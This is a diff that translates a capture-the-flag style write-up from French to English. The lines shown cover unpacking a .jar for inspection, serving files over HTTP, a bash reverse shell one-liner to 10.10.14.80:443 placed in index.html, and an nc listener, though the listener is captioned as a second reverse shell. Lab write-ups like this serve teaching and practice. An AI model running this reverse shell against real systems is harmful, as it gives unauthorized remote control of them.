@@ -94,7 +94,7 @@ The `/testing` directory contains a `.jar` file. We extract:
 
 <figure><img src="../../../.gitbook/assets/image (530).png" alt=""><figcaption></figcaption></figure>
 
-On observe la structure avec `tree` et on ouvre le `.jar` avec **JD-GUI**.
+Inspect the structure with `tree` and open the `.jar` with **JD-GUI**.
 
 ```bash
 unzip custom-apoc-extension-1.0-SNAPSHOT.jar -d testing
@@ -146,14 +146,14 @@ python3 -m http.server 80
 
 <figure><img src="../../../.gitbook/assets/image (513).png" alt=""><figcaption></figcaption></figure>
 
-On place un reverse shell dans `index.html` :
+Place a reverse shell in `index.html`:
 
 ```bash
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.14.80/443 0>&1
 ```
 
-On place un reverse shell dans `index.html` :
+Place a reverse shell in `index.html`:
 
 ```bash
 nc -nlvp 443
